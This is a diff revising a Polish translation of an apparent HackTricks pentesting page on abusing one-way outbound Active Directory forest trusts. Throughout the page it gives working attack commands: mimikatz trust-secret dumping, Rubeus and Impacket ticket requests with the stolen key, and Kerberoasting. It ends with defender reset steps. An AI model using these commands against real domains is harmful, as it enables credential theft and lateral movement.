@@ -1,12 +1,13 @@
-# Zewnętrzna domena lasu - jednokierunkowe (wychodzące)
+# <span class="translation-source-anchor" id="external-forest-domain---one-way-outbound"></span>Domena zewnętrznego lasu — jednokierunkowe (wychodzące)
 
 {{#include ../../banners/hacktricks-training.md}}
 
-W tym scenariuszu **Twoja domena** **nadaje pewne uprawnienia** podmiotom z **innej domeny/lasu**.
+W tym scenariuszu **Twoja domena** **ufa** niektórym **podmiotom zabezpieczeń** z **innej domeny/lasu**.
 
-## Enumeracja
+## <span class="translation-source-anchor" id="enumeration"></span>Rozpoznanie
 
-### Zaufanie wychodzące
+### <span class="translation-source-anchor" id="outbound-trust"></span>Zaufanie wychodzące
+
 ```bash
 # Notice Outbound trust
 Get-DomainTrust
@@ -28,46 +29,58 @@ MemberName              : S-1-5-21-1028541967-2937615241-1935644758-1115
 MemberDistinguishedName : CN=S-1-5-21-1028541967-2937615241-1935644758-1115,CN=ForeignSecurityPrincipals,DC=DOMAIN,DC=LOCAL
 ## Note how the members aren't from the current domain (ConvertFrom-SID won't work)
 ```
-Jeśli moduł AD jest dostępny, przeanalizuj również bezpośrednio **Trusted Domain Object (TDO)**. Dostarczy to surowych danych zaufania opartych na LDAP, których później potrzebujesz, aby zdecydować, czy łatwiejszą ścieżką będzie **FSP/group abuse**, czy **trust-account abuse**:
+
+Jeśli masz dostępny moduł AD, sprawdź również bezpośrednio **obiekt zaufanej domeny (TDO)** . Pozwoli to uzyskać surowe dane zaufania oparte na LDAP, których później będziesz potrzebować, aby zdecydować, czy łatwiejszą drogą jest **nadużycie FSP/grupy** , czy **nadużycie konta zaufania**:
+
 ```powershell
 # Enumerate the TDO created for the foreign forest/domain
 Get-ADObject -LDAPFilter '(objectClass=trustedDomain)' -SearchBase "CN=System,$((Get-ADDomain).DistinguishedName)" -Properties trustDirection,trustType,trustAttributes,flatName,securityIdentifier,whenCreated,whenChanged |
-Select Name,flatName,trustDirection,trustType,trustAttributes,securityIdentifier,whenCreated,whenChanged
+  Select Name,flatName,trustDirection,trustType,trustAttributes,securityIdentifier,whenCreated,whenChanged
 
 # Fast trust hygiene check from the outbound side
 Get-ADTrust -Identity ext.local -Properties ForestTransitive,SelectiveAuthentication,SIDFilteringQuarantined,SIDFilteringForestAware,TGTDelegation
 ```
-Powinieneś również ustalić, gdzie obce principals z `CN=ForeignSecurityPrincipals` faktycznie otrzymały uprawnienia. Typowe przypadki to:
 
-- **Local admin** na serwerze/DC w bieżącej domenie
-- Członkostwo w **custom domain group**, która ma ACL nad użytkownikami/komputerami/GPO
-- Uprawnienia do modyfikowania **computer objects**, które później mogą stać się [RBCD](resource-based-constrained-delegation.md), jeśli konfiguracja trustu na to pozwala
+Warto również sprawdzić, gdzie faktycznie przyznano dostęp obcym podmiotom zabezpieczeń z `CN=ForeignSecurityPrincipals`. Typowe okazje to:
 
-## Trust Account Attack
+- **Lokalny administrator** na serwerze/kontrolerze domeny w bieżącej domenie
+- Członkostwo w **niestandardowej grupie domenowej** , która ma listy ACL dotyczące użytkowników/komputerów/obiektów GPO
+- Uprawnienia do modyfikowania **obiektów komputerów**, co może później umożliwić [RBCD](resource-based-constrained-delegation.md), jeśli pozwala na to konfiguracja zaufania
 
-Gdy one-way trust zostaje utworzony z domain/forest **B** do domain/forest **A** (**B trusts A**), w **A** zostaje utworzone **trust account** dla **B**. Z perspektywy outbound trust w **A** jest to przydatne, ponieważ po późniejszym przejęciu **B** (strony ufającej) możesz zrzucić znajdujący się tam trust secret i uwierzytelnić się z powrotem do **A** jako `B$`.<sup>[[1]](#references)</sup>
+## <span class="translation-source-anchor" id="trust-account-attack"></span>Atak na konto zaufania
 
-Najważniejszym aspektem, który należy tu zrozumieć, jest to, że hasło i materiał Kerberos dla tego trust account można wyciągnąć z Domain Controller w **trusting domain** za pomocą:<sup>[[1]](#references)</sup>
+Gdy między domeną/lasem **B** a domeną/lasem **A** zostaje ustanowione zaufanie jednokierunkowe (**B ufa A**), w domenie **A** tworzone jest **konto zaufania** dla domeny **B** . Z perspektywy zaufania wychodzącego w domenie **A** ma to znaczenie, ponieważ jeśli później uda Ci się przejąć domenę **B** (stronę ufającą), możesz zrzucić znajdujący się tam sekret zaufania i uwierzytelnić się z powrotem w domenie **A** jako `B$`.<sup>[[1]](#references)</sup>
+
+Najważniejsze jest zrozumienie, że hasło i dane Kerberos dla tego konta zaufania można wyodrębnić z kontrolera domeny w domenie **ufającej** za pomocą:<sup>[[1]](#references)</sup>
+
 ```bash
 Invoke-Mimikatz -Command '"lsadump::trust /patch"' -ComputerName dc.my.domain.local
 ```
-Działa to, ponieważ konto relacji zaufania utworzone w domenie **trusted** jest włączonym podmiotem, który uzyskuje podstawowe uprawnienia zwykłego użytkownika domeny. Często wystarcza to do rozpoczęcia enumeracji LDAP, żądania ticketów i znalezienia kolejnej ścieżki eskalacji.<sup>[[1]](#references)</sup>
 
-W scenariuszu, w którym `ext.local` jest domeną **trusting**, a `root.local` domeną **trusted**, konto użytkownika o nazwie `EXT$` zostaje utworzone wewnątrz `root.local`. Zrzucenie kluczy relacji zaufania z `ext.local` ujawnia dane uwierzytelniające, których można użyć jako `root.local\EXT$` przeciwko `root.local`:<sup>[[1]](#references)</sup>
+Dzieje się tak, ponieważ konto zaufania utworzone w domenie **zaufanej** jest włączonym podmiotem, który otrzymuje podstawowe uprawnienia zwykłego użytkownika domeny. Często wystarcza to, by rozpocząć enumerację LDAP, zażądać biletów i znaleźć kolejną ścieżkę eskalacji uprawnień.<sup>[[1]](#references)</sup>
+
+W scenariuszu, w którym `ext.local` jest domeną **ufającą** , a `root.local` domeną **zaufaną** , w domenie `root.local` tworzone jest konto użytkownika o nazwie `EXT$`. Zrzucenie kluczy zaufania z `ext.local` ujawnia poświadczenia, których można użyć jako `root.local\EXT$` w domenie `root.local`:<sup>[[1]](#references)</sup>
+
 ```bash
 lsadump::trust /patch
 ```
-Następnie użyj wyodrębnionego klucza **RC4**, aby uwierzytelnić się jako `root.local\EXT$` wewnątrz `root.local`:<sup>[[1]](#references)</sup>
+
+Następnie użyj wyodrębnionego klucza **RC4** , aby uwierzytelnić się jako `root.local\EXT$` w domenie `root.local`:<sup>[[1]](#references)</sup>
+
 ```bash
 .\Rubeus.exe asktgt /user:EXT$ /domain:root.local /rc4:<RC4> /dc:dc.root.local /ptt
 ```
-Następnie wykonaj enumerację zaufanej domeny jako ten principal, na przykład poprzez Kerberoasting wysokowartościowego SPN w `root.local`:<sup>[[1]](#references)</sup>
+
+Następnie przeprowadź enumerację zaufanej domeny jako ten podmiot, na przykład wykonując Kerberoasting SPN o wysokiej wartości w domenie `root.local`:<sup>[[1]](#references)</sup>
+
 ```bash
 .\Rubeus.exe kerberoast /user:svc_sql /domain:root.local /dc:dc.root.local
 ```
-### Z systemu Linux
 
-Jeśli odzyskałeś klucz konta zaufania **RC4**, ta sama metoda działa z systemu Linux za pomocą Impacket:
+### <span class="translation-source-anchor" id="from-linux"></span>W systemie Linux
+
+Jeśli udało Ci się odzyskać klucz konta zaufania **RC4** , tę samą metodę można zastosować w systemie Linux za pomocą Impacket:
+
 ```bash
 python getTGT.py -dc-ip dc.root.local root.local/EXT\$ -hashes :<RC4>
 export KRB5CCNAME=EXT\$.ccache
@@ -78,41 +91,43 @@ GetUserSPNs.py -request -k -no-pass -dc-ip dc.root.local root.local/EXT\$ -outpu
 # Or reduce noise and request only one user
 GetUserSPNs.py -request-user svc_sql -k -no-pass -dc-ip dc.root.local root.local/EXT\$
 ```
-Jeśli **RC4** nie jest akceptowany, użyj odzyskanego **hasła w postaci jawnego tekstu** (lub wyprowadzonych kluczy **AES**) i ponownie wykorzystaj standardowe procedury [Over-Pass-the-Hash / Pass-the-Key](over-pass-the-hash-pass-the-key.md) oraz [Kerberoast](kerberoast.md) z tego footholdu.
 
-### Pułapki dotyczące materiału kluczowego
+Jeśli **RC4** nie jest akceptowany, użyj odzyskanego **hasła w postaci jawnego tekstu** (lub wyprowadzonych kluczy **AES** ) i skorzystaj ze standardowych procedur [Over-Pass-the-Hash / Pass-the-Key](over-pass-the-hash-pass-the-key.md) oraz [Kerberoast](kerberoast.md), wykorzystując uzyskany dostęp.
 
-Nie pomyl **kluczy trust** z **poświadczeniami konta trust**:<sup>[[1]](#references)</sup>
+### <span class="translation-source-anchor" id="key-material-gotchas"></span>Pułapki związane z materiałem kluczowym
 
-- W relacji one-way trust obie strony przechowują **TDO**, ale właściwe konto użytkownika **`EXT$` istnieje wyłącznie w trusted domain**.
-- Aktualne hasło konta trust jest odzwierciedlone w sekrecie trust TDO (`NewPassword` / current trust key).
-- Klucz trust **RC4** jest najłatwiejszym do ponownego wykorzystania artefaktem w `asktgt` jako konto trust; w konfiguracjach domyślnych jest to zwykle działający enctype, ponieważ konto trust często ma puste `msDS-SupportedEncryptionTypes`.
-- Jeśli myślisz o kluczach trust **AES**, pamiętaj, że nie są one wymienne z kluczami AES konta trust, ponieważ wartości salt są różne.
+Nie myl **kluczy zaufania** z **poświadczeniami konta zaufania**:<sup>[[1]](#references)</sup>
 
-Dlatego w przypadku techniki opisanej na tej stronie preferuj zrzut materiału **RC4** albo odzyskane **hasło w postaci jawnego tekstu**.<sup>[[1]](#references)</sup>
+- W przypadku zaufania jednokierunkowego obie strony przechowują **TDO**, ale rzeczywiste konto użytkownika **`EXT$` istnieje tylko w domenie zaufanej**.
+- Aktualne hasło konta zaufania jest odzwierciedlone w tajnym składniku zaufania TDO (`NewPassword` / bieżący klucz zaufania).
+- Klucz zaufania **RC4** to najłatwiejszy do ponownego wykorzystania artefakt w `asktgt` w roli konta zaufania; w domyślnych konfiguracjach jest to zwykle działający typ szyfrowania, ponieważ konto zaufania często ma pustą wartość `msDS-SupportedEncryptionTypes`.
+- Jeśli rozważasz użycie **kluczy zaufania AES**, pamiętaj, że nie można ich stosować zamiennie z kluczami AES konta zaufania, ponieważ różnią się wartościami soli.
 
-### Pozyskiwanie hasła w postaci jawnego tekstu
+Dlatego w przypadku techniki opisanej na tej stronie wybierz zrzut **materiału RC4** albo odzyskane hasło w postaci **jawnej** .<sup>[[1]](#references)</sup>
 
-W poprzednim przepływie użyto hasha trust zamiast **hasła w postaci jawnego tekstu** (które również jest **zrzucane przez mimikatz**).<sup>[[1]](#references)</sup>
+### <span class="translation-source-anchor" id="gathering-cleartext-trust-password"></span>Pozyskiwanie jawnego hasła zaufania
 
-Hasło w postaci jawnego tekstu można uzyskać, konwertując wynik \[ CLEAR ] z mimikatz z formatu szesnastkowego i usuwając bajty null `\x00`:<sup>[[1]](#references)</sup>
+W poprzednim scenariuszu użyto skrótu zaufania zamiast **jawnego hasła** (które również jest **zrzucane przez mimikatz**).<sup>[[1]](#references)</sup>
 
-![Trust Account Attack - Pozyskiwanie hasła w postaci jawnego tekstu: Hasło w postaci jawnego tekstu można uzyskać, konwertując wynik ( CLEAR ) z mimikatz z formatu szesnastkowego i usuwając bajty null...](<../../images/image (938).png>)
+Jawne hasło można uzyskać, konwertując dane wyjściowe \[ CLEAR ] programu mimikatz z zapisu szesnastkowego i usuwając bajty zerowe `\x00`:<sup>[[1]](#references)</sup>
 
-Czasami podczas tworzenia relacji trust użytkownik musi wpisać hasło dla trust. W tej demonstracji kluczem jest oryginalne hasło trust, dlatego jest ono czytelne dla człowieka. Gdy klucz jest rotowany (domyślnie: co 30 dni), hasło w postaci jawnego tekstu zwykle przestaje być czytelne dla człowieka, ale nadal jest technicznie użyteczne.<sup>[[1]](#references)</sup>
+![Atak na konto zaufania — pozyskiwanie jawnego hasła zaufania: jawne hasło można uzyskać, konwertując dane wyjściowe ( CLEAR ) programu mimikatz z zapisu szesnastkowego i usuwając bajty zerowe...](<../../images/image (938).png>)
 
-Hasła w postaci jawnego tekstu można użyć do przeprowadzenia standardowego uwierzytelniania jako konto trust, jako alternatywy dla żądania TGT przy użyciu sekretnego klucza Kerberos konta trust. Tutaj zapytanie do `root.local` z `ext.local` o członków `Domain Admins`:<sup>[[1]](#references)</sup>
+Podczas tworzenia relacji zaufania użytkownik musi czasem wpisać hasło zaufania. W tej demonstracji klucz jest pierwotnym hasłem zaufania, czytelnym dla człowieka. Gdy klucz jest rotowany (domyślnie co 30 dni), jawny tekst zwykle przestaje być czytelny dla człowieka, ale nadal można go technicznie używać.<sup>[[1]](#references)</sup>
 
-![Trust Account Attack - Pozyskiwanie hasła w postaci jawnego tekstu: Hasła w postaci jawnego tekstu można użyć do przeprowadzenia standardowego uwierzytelniania jako konto trust, jako alternatywy dla żądania TGT...](<../../images/image (792).png>)
+Jawnego hasła można użyć do standardowego uwierzytelniania jako konto zaufania, zamiast żądać biletu TGT z użyciem klucza tajnego Kerberos tego konta. Tutaj przeszukujemy `root.local` z poziomu `ext.local` w poszukiwaniu członków grupy `Domain Admins`:<sup>[[1]](#references)</sup>
 
-### Ograniczenia praktyczne
+![Atak na konto zaufania — pozyskiwanie jawnego hasła zaufania: jawnego hasła można użyć do standardowego uwierzytelniania jako konto zaufania, zamiast żądać biletu TGT...](<../../images/image (792).png>)
+
+### <span class="translation-source-anchor" id="practical-limitations"></span>Ograniczenia praktyczne
 
 > [!WARNING]
-> Konta trust są nietypowymi principalami. Logowania interaktywne, takie jak **RUNAS / console / RDP**, nie są tutaj oczekiwaną ścieżką, a próby uwierzytelniania **NTLM** mogą zakończyć się błędem `STATUS_NOLOGON_INTERDOMAIN_TRUST_ACCOUNT`. Zamiast tego zaplanuj logowania sieciowe **Kerberos** (`asktgt`, LDAP, CIFS, Kerberoast).<sup>[[1]](#references)</sup>
+> Konta zaufania to kłopotliwe podmioty. Logowanie interaktywne, takie jak **RUNAS / konsola / RDP** , nie jest w tym przypadku typowym rozwiązaniem, a próby uwierzytelniania **NTLM** mogą kończyć się błędem `STATUS_NOLOGON_INTERDOMAIN_TRUST_ACCOUNT`. Zamiast tego planuj **logowanie sieciowe Kerberos** (`asktgt`, LDAP, CIFS, Kerberoast).<sup>[[1]](#references)</sup>
 
-### Uwaga dotycząca persistence / cleanup
+### <span class="translation-source-anchor" id="persistence--cleanup-note"></span>Informacja o utrzymaniu dostępu i usuwaniu śladów
 
-Jeśli obrońcy zorientują się, że trusted domain została przejęta, powinni zrotować sekret trust **po obu stronach** za pomocą `netdom trust ... /resetOneSide ...`. Z perspektywy operatora ma to znaczenie, ponieważ **ręczny reset natychmiast unieważnia stary materiał trust**, podczas gdy standardowa rotacja hasła trust zachowuje bieżące/poprzednie wartości w trakcie rollover.<sup>[[2]](#references)</sup>
+Jeśli obrońcy zorientują się, że domena ufająca została przejęta, powinni zmienić tajny składnik zaufania **po obu stronach** za pomocą polecenia `netdom trust ... /resetOneSide ...`. Z perspektywy operatora ma to znaczenie, ponieważ **ręczne resetowanie natychmiast unieważnia poprzedni materiał zaufania**, podczas gdy przy standardowej rotacji hasła zaufania bieżąca i poprzednia wartość pozostają dostępne przez okres przejściowy.<sup>[[2]](#references)</sup>
+
 ```bash
 # Run once from the trusted side
 netdom trust root.local /domain:ext.local /resetOneSide /passwordT:<NEWPASS> /userO:administrator /passwordO:*
@@ -120,9 +135,10 @@ netdom trust root.local /domain:ext.local /resetOneSide /passwordT:<NEWPASS> /us
 # Run once from the trusting side
 netdom trust ext.local /domain:root.local /resetOneSide /passwordT:<NEWPASS> /userO:administrator /passwordO:*
 ```
-## Odnośniki
 
-- [1] [SID filter jako granica bezpieczeństwa między domenami? (Część 7) – atak na konto zaufania – od ufającej do zaufanej](https://itm8.com/articles/sid-filter-as-security-boundary-between-domains-part-7)
-- [2] [Odzyskiwanie lasu AD – resetowanie hasła zaufania](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/manage/forest-recovery-guide/ad-forest-recovery-reset-trust)
+## <span class="translation-source-anchor" id="references"></span>Źródła
+
+- [1] [Filtr SID jako granica bezpieczeństwa między domenami? (część 7) — atak na konto zaufania — z domeny ufającej do zaufanej](https://itm8.com/articles/sid-filter-as-security-boundary-between-domains-part-7)
+- [2] [Odzyskiwanie lasu AD — resetowanie hasła zaufania](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/manage/forest-recovery-guide/ad-forest-recovery-reset-trust)
 
 {{#include ../../banners/hacktricks-training.md}}
